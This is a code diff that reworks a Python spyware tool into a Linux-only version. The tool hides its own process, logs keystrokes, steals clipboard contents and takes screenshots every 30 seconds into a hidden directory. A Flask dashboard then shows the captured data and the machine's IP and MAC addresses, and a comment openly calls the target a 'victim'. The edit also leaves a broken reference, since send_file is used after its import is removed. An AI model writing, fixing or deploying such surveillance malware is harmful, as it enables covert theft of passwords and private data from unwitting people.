@@ -1,10 +1,10 @@
+#!/usr/bin/env python3
 import os
 import sys
-import platform
 import threading
 import time
 import pyperclip
-from flask import Flask, render_template_string, send_file
+from flask import Flask, render_template_string
 import pynput.keyboard
 from pynput.keyboard import Key, Listener
 import pyautogui
@@ -13,22 +13,14 @@ import socket
 import uuid
 import psutil
 
-# ===== [OS DETECTION] =====
-OS = platform.system().lower()
-LOG_FILE = {
-    "windows": os.path.join(os.getenv('APPDATA'), 'Microsoft', 'Windows', 'logs.txt'),
-    "linux": '/var/log/system.logs',
-    "darwin": os.path.expanduser('~/Library/Logs/keylogger.log')
-}[OS]
+# ===== [CONFIG] =====
+LOG_FILE = "/var/log/system.logs"  # Hidden log file
+SCREENSHOT_DIR = "/var/log/screenshots"  # Screenshot storage
 
 # ===== [STEALTH MODE] =====
-def hide_console():
-    if OS == "windows":
-        import ctypes
-        ctypes.windll.kernel32.FreeConsole()
-    elif OS == "linux":
-        os.system("nohup " + sys.argv[0] + " > /dev/null 2>&1 &")
-        sys.exit()
+def hide_process():
+    os.system(f"nohup {sys.argv[0]} > /dev/null 2>&1 &")
+    sys.exit()
 
 # ===== [KEYLOGGER CORE] =====
 def on_press(key):
@@ -52,8 +44,8 @@ def on_press(key):
                 f.write(' [DEL] ')
             else:
                 f.write(f'{key.char}')
-    except Exception as e:
-        pass  # Silent fail (no errors)
+    except:
+        pass
 
 # ===== [CLIPBOARD STEALER] =====
 def steal_clipboard():
@@ -68,10 +60,11 @@ def steal_clipboard():
 
 # ===== [SCREENSHOT CAPTURE] =====
 def capture_screenshot():
+    os.makedirs(SCREENSHOT_DIR, exist_ok=True)
     while True:
         try:
             screenshot = ImageGrab.grab()
-            screenshot.save(f"screenshot_{int(time.time())}.png")
+            screenshot.save(f"{SCREENSHOT_DIR}/screenshot_{int(time.time())}.png")
         except:
             pass
         time.sleep(30)
@@ -93,7 +86,7 @@ HTML_TEMPLATE = """
 <!DOCTYPE html>
 <html>
 <head>
-    <title>🔥 Advanced Keylogger Dashboard 🔥</title>
+    <title>🐧 Linux Keylogger Dashboard 🐧</title>
     <style>
         body { background: #121212; color: #00ff00; font-family: monospace; }
         .logs { white-space: pre; border: 1px solid #00ff00; padding: 10px; }
@@ -101,8 +94,8 @@ HTML_TEMPLATE = """
     </style>
 </head>
 <body>
-    <h1>👹 ADVANCED KEYLOGGER DASHBOARD 👹</h1>
-    <h2>OS: {{ os }} | IP: {{ ip }} | MAC: {{ mac }}</h2>
+    <h1>👹 LINUX KEYLOGGER DASHBOARD 👹</h1>
+    <h2>Hostname: {{ hostname }} | IP: {{ ip }} | MAC: {{ mac }}</h2>
     <h3>Keystrokes:</h3>
     <div class="logs">{{ logs }}</div>
     <h3>Screenshots:</h3>
@@ -122,17 +115,17 @@ def show_logs():
     except:
         logs = "No logs yet... or the victim ain't typing shit 😈"
 
-    screenshots = [f for f in os.listdir() if f.startswith('screenshot_')]
-    return render_template_string(HTML_TEMPLATE, logs=logs, os=OS.upper(), ip=socket.gethostbyname(socket.gethostname()), mac=mac, screenshots=screenshots)
+    screenshots = [f"/screenshots/{f}" for f in os.listdir(SCREENSHOT_DIR) if f.endswith('.png')]
+    return render_template_string(HTML_TEMPLATE, logs=logs, hostname=socket.gethostname(), ip=socket.gethostbyname(socket.gethostname()), mac=mac, screenshots=screenshots)
 
-@app.route('/download/<filename>')
-def download_file(filename):
-    return send_file(filename, as_attachment=True)
+@app.route('/screenshots/<filename>')
+def get_screenshot(filename):
+    return send_file(f"{SCREENSHOT_DIR}/{filename}")
 
 # ===== [MAIN EXECUTION] =====
 if __name__ == '__main__':
-    # Hide console (stealth mode)
-    hide_console()
+    # Hide process (stealth mode)
+    hide_process()
 
     # Steal system info
     steal_system_info()
